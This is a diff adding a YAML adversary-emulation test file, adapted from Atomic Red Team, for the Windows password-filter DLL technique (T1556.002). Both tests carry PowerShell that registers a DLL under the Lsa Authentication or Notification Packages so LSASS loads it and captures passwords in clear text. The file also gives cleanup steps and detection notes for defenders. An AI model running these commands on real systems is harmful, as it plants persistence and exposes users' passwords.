@@ -1,0 +1,129 @@
+attack_technique: T1556.002
+display_name: 'Modify Authentication Process: Password Filter DLL'
+tactics:
+  - persistence
+  - credential-access
+  - defense-impairment
+description: Adversaries register password filter or authentication package DLLs that LSASS loads, receiving passwords
+  in clear text when they change.
+defenses:
+  - LSA protection (RunAsPPL) and monitoring the Notification and Authentication Packages values.
+  - Restricting administrator rights on domain controllers.
+tests:
+  - id: 733be5a0-de85-431a-8c16-d48d5e5ebe67
+    name: DLL registered as an LSA authentication package
+    description: Copies the DLL to System32 and adds it to the Lsa Authentication Packages list, so LSASS loads it
+      at boot.
+    source:
+      type: art
+      art_guid: 91580da6-bc6e-431b-8b88-ac77180005f2
+      art_name: Install Additional Authentication Packages
+      changes: The DLL comes from the hash-pinned manifest; skipped if a file with its name exists in System32; the
+        runner saves and restores the value exactly (ART exports and re-imports the whole Lsa key); nothing is loaded
+        until a reboot, and a loaded filter writes passwords to c:\windows\temp\logFile.txt in clear text, so lab
+        hosts only; success checks the value lists the DLL; cleanup deletes it.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      dll_name:
+        description: DLL name in System32.
+        type: string
+        default: AtomicRedTeamPWFilter.dll
+    dependencies:
+      - tool: art-t1556-002-pwfilter
+      - check: if (Test-Path "$env:SystemRoot\System32\#{dll_name}") { exit 1 } else { exit 0 }
+        shell: powershell
+        description: No file with the DLL's name exists in System32
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Control\Lsa
+        value: Authentication Packages
+    execute:
+      shell: powershell
+      command: |
+        Copy-Item "#{tool:art-t1556-002-pwfilter}" "$env:SystemRoot\System32\#{dll_name}"
+        $name = [IO.Path]::GetFileNameWithoutExtension("#{dll_name}")
+        $k = "HKLM:\SYSTEM\CurrentControlSet\Control\Lsa"
+        $cur = @((Get-Item $k).GetValue("Authentication Packages")) | Where-Object { $_ }
+        New-ItemProperty -Path $k -Name "Authentication Packages" -PropertyType MultiString -Value (@($cur) + $name) -Force | Out-Null
+        if ((Get-Item $k).GetValue("Authentication Packages") -notcontains $name) { exit 1 }
+        exit 0
+    success_criteria: Authentication Packages lists the DLL.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:SystemRoot\System32\#{dll_name}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:SystemRoot\System32\#{dll_name}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: New DLLs in System32 added to Notification Packages or Authentication Packages under the Lsa key, and
+        LSASS loading them at boot (password filters see every password change in clear text).
+      false_positives: Password policy products install filters through signed installers.
+    references:
+      - https://attack.mitre.org/techniques/T1556/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1556.002/T1556.002.yaml
+
+  - id: bff5c7d7-53be-4621-864e-afb3594d811c
+    name: Password filter DLL registered in Notification Packages
+    description: Copies ART's password filter DLL to System32 and adds it to the Lsa Notification Packages list, so
+      LSASS loads it at boot and passes it every password change.
+    source:
+      type: art
+      art_guid: a7961770-beb5-4134-9674-83d7e1fa865c
+      art_name: Install and Register Password Filter DLL
+      changes: The DLL comes from the hash-pinned manifest; skipped if a file with its name exists in System32; the
+        runner saves and restores the value exactly (ART exports and re-imports the whole Lsa key); nothing is loaded
+        until a reboot, and a loaded filter writes passwords to c:\windows\temp\logFile.txt in clear text, so lab
+        hosts only; success checks the value lists the DLL; cleanup deletes it.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      dll_name:
+        description: DLL name in System32.
+        type: string
+        default: AtomicRedTeamPWFilter.dll
+    dependencies:
+      - tool: art-t1556-002-pwfilter
+      - check: if (Test-Path "$env:SystemRoot\System32\#{dll_name}") { exit 1 } else { exit 0 }
+        shell: powershell
+        description: No file with the DLL's name exists in System32
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Control\Lsa
+        value: Notification Packages
+    execute:
+      shell: powershell
+      command: |
+        Copy-Item "#{tool:art-t1556-002-pwfilter}" "$env:SystemRoot\System32\#{dll_name}"
+        $name = [IO.Path]::GetFileNameWithoutExtension("#{dll_name}")
+        $k = "HKLM:\SYSTEM\CurrentControlSet\Control\Lsa"
+        $cur = @((Get-Item $k).GetValue("Notification Packages")) | Where-Object { $_ }
+        New-ItemProperty -Path $k -Name "Notification Packages" -PropertyType MultiString -Value (@($cur) + $name) -Force | Out-Null
+        if ((Get-Item $k).GetValue("Notification Packages") -notcontains $name) { exit 1 }
+        exit 0
+    success_criteria: Notification Packages lists the DLL.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:SystemRoot\System32\#{dll_name}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:SystemRoot\System32\#{dll_name}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: New DLLs in System32 added to Notification Packages or Authentication Packages under the Lsa key, and
+        LSASS loading them at boot (password filters see every password change in clear text).
+      false_positives: Password policy products install filters through signed installers.
+    references:
+      - https://attack.mitre.org/techniques/T1556/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1556.002/T1556.002.yaml
